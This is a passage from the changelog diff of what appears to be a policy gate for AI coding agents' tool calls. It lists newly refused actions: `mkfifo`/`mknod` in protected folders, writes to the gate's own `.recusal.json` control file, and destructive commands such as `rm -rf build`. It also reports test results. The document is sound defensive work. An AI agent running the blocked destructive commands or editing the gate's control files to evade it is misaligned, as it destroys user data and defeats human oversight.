+  `mkfifo`, `mknod`), as is creating one inside a folder protected as a tree. Creating
+  files elsewhere, and reading the protected path, are not.
+- **A write to `.recusal.json` is refused**, by a file tool, a patch or a shell line, with or
+  without a settings file: it is a control path, as the gate's own files are.
+- **A `destructive_command` finding names its operations** (`context["operations"]`, for
+  example `["rm -r"]`), so an exception never depends on a refusal's wording.
+- **`recusal demo` and the command's description say what the gate is:** "a gate for agent
+  tool calls", and the refusal "came from your policy, before the tool ran".
+
+### Tested
+
+- Ordinary developer work: 116 lines (Python packaging and tests, git, Node, databases,
+  containers, files in the project); 114 pass and 2 are known over-refusals, listed in
+  `tests/fixtures/developer_day.json`.
+- An upgrade from the released 0.21.0 wheel to this release's wheel, in one project, for
+  Claude Code and an audited Codex gate: the gates kept their decisions, and after `init`
+  wrote new ones, `rm -rf build` changed from refused, to deferred with the home entry, to
+  refused with the project's `protect` entry, with the gate, `doctor` and the verified
+  audit log in agreement.
+- The time a gate adds to each call on Windows: about 140 ms warm, 250 ms with no bytecode
+  cache; Python's own start is 19 ms of it.
+
 ## [0.21.0] - 2026-12-11
 
 A MINOR release of the kernel under `STABILITY.md`: the default deny-list adds the
